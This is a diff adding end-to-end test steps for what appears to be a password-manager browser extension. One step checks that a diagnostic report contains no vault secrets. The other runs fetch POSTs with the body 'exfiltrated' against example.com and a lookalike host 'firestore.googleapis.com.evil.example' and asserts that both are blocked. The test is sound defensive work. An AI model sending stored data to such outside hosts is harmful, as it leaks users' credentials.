@@ -199,6 +199,32 @@ try {
     await popup.getByText("Local test site").first().waitFor({ timeout: 60_000 });
   });
 
+  await step("diagnostic report has counts but no vault contents", async () => {
+    await popup.getByRole("button", { name: "⚙" }).click();
+    await popup.getByRole("button", { name: "Show diagnostic report" }).click();
+    const report = await popup.locator("pre").textContent({ timeout: 15_000 });
+    assert.match(report, /items: 1 logins, 0 notes, 0 cards, 2 passkeys, 0 unreadable/);
+    for (const secret of ["alice", "s3cret-pass-123", "Local test site", MASTER, `localhost:${PORT}`]) {
+      assert.ok(!report.includes(secret), `diagnostic report leaks "${secret}"`);
+    }
+  });
+
+  await step("extension can't send data to hosts outside its allowlist", async () => {
+    const attempt = (url) =>
+      worker.evaluate(async (target) => {
+        try {
+          await fetch(target, { method: "POST", body: "exfiltrated", mode: "no-cors" });
+          return "sent";
+        } catch {
+          return "blocked";
+        }
+      }, url);
+    // Control: the local emulator range is allowed, so a block below is the policy, not the network.
+    assert.equal(await attempt(`http://127.0.0.1:${PORT}/login.html`), "sent");
+    assert.equal(await attempt("https://example.com/collect"), "blocked");
+    assert.equal(await attempt("https://firestore.googleapis.com.evil.example/v1"), "blocked");
+  });
+
   console.log(`\nExtension E2E passed:\n${results.join("\n")}`);
 } catch (error) {
   console.log(`\nExtension E2E FAILED:\n${results.join("\n")}\n`);
